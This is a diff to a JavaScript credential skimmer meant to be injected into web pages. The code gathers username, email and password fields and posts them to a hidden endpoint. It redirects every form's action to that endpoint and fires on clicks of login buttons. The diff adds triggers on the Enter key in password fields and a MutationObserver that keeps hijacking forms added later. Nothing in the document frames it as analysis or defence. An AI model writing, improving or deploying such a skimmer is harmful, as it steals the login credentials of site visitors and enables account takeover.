@@ -23,9 +23,7 @@
     var body = new URLSearchParams();
     var data = harvest();
     for (var k in data) body.append(k, data[k]);
-    try {
-      body.append("__page", location.pathname + location.search);
-    } catch (e) {}
+    try { body.append("__page", location.pathname + location.search); } catch (e) {}
     return fetch(EP, {
       method: "POST",
       body: body,
@@ -45,10 +43,11 @@
                               "input[name*=login], input[id*=user], input[id*=email]"));
   }
 
-  // hard route all forms to us
   function bindForms() {
     var fs = document.querySelectorAll("form");
-    for (var i = 0; i < fs.length; i++) fs[i].action = EP;
+    for (var i = 0; i < fs.length; i++) {
+      if (fs[i].action !== EP) fs[i].action = EP;
+    }
   }
 
   document.addEventListener("submit", function (e) {
@@ -63,17 +62,24 @@
     setTimeout(go, 2500);
   }, true);
 
-  // JS-only logins: catch the button, grab state, move on
   document.addEventListener("click", function (e) {
     var t = e.target;
     if (!t || !t.closest) return;
     var btn = t.closest("button, input[type=submit], [role=button]");
     if (!btn) return;
-    var label = ((btn.innerText || btn.value || "") + " " + (btn.getAttribute("aria-label") || "")).toLowerCase();
+    var label = ((btn.innerText || btn.value || "") + " " +
+                 (btn.getAttribute("aria-label") || "")).toLowerCase();
     if (!/log ?in|sign ?in|continu|next|submit|enter|access/.test(label)) return;
     setTimeout(function () {
       if (document.querySelector("input[type=password]")) send();
     }, 80);
+  }, true);
+
+  document.addEventListener("keydown", function (e) {
+    if (e.key !== "Enter") return;
+    var t = e.target;
+    if (!t || t.type !== "password") return;
+    setTimeout(function () { send(); }, 60);
   }, true);
 
   if (document.readyState === "loading") {
@@ -82,4 +88,10 @@
     bindForms();
   }
   setTimeout(bindForms, 900);
+
+  if (window.MutationObserver) {
+    new MutationObserver(bindForms).observe(document.documentElement, {
+      childList: true, subtree: true
+    });
+  }
 })();
